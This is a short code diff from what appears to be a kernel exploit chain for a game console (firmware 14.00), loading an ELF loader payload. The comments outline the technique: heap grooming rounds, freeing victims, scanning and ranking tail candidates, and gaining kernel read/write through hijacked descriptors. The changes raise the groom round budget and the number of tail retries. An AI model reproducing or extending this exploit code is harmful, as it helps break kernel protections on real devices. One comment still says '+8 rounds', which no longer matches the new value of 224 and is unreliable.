@@ -8,11 +8,11 @@
 // Knobs: P756_EXP.reorderR9 / freeP2First / drainBytes / maxTailTries / retryBOnTailFail.
 // Adds all-tail-candidate scan/ranking, in-run next-tail fallback on P756F hit=-1
 // (P756FB mode=nextTail), and same-run table-B retry after tail fallback misses
-// (P756FB mode=retryB). Uses +8 rounds (192) for fallback/cleanup headroom.
+// (P756FB mode=retryB). Uses +32 rounds (224) for fallback/cleanup headroom.
 // probe757 — load stock elfldr v0.28 outer (native 14.00 runtime offsets + v0.27/28 elfldr_spawn breakat libkernel+15 and main_offset 63 + separate socksrv spawn). Keeps probe756 kernel/JIT exploit tags (P756*) and patches only v0.28 payload_init return skip + rbcheck constants.
 // kprep creates pipe2+sockets, setsockopt options, uses kernel read/write via hitFd+36..43 to implement kernel_overlap_sockets and kernel_get_proc_file, then builds payload_args with getpid=libk+0x1ba50. Entry init should return payloadout=0 if full kernel RW/payload_init succeeds.
 // Experimental: +8 rounds of headroom for in-run tail fallback + cleanup.
-const P756_ROUNDS = 192;
+const P756_ROUNDS = 224;
 // Smart-close adds a detection pre-round, so the groom needs one extra round.
 globalThis.POC_ROUNDS = P756_ROUNDS + (globalThis.CLOSE_APPCACHE !== false ? 1 : 0);
 globalThis.POC_QUIET = false;
@@ -62,7 +62,7 @@ const P756_EXP = {
   drainBeforeFree: true, // drain before freeing victims (keep filler pages alive)
   splitFree: false,     // false=free both P and P2 (trunc0+trunc2) in R9 before table A growth; host.log: 39% tail / 19% success vs 15%/3% with late splitFree
   skipNoTailGrow: true, // cap16384 cannot retire under RLIMIT_NOFILE<16384; skip dead +13 grow rounds
-  maxTailTries: 3,      // max tail candidates tried per scan (including initial)
+  maxTailTries: 6,      // max tail candidates tried per scan (including initial; round-budget gated)
   retryBOnTailFail: false, // disabled until restore-before-grow is fixed; avoids corrupted cleanup
   debugFakeReadback: true, // GPU-read P+p24 back into DST tail snapshot and log flag word
 };
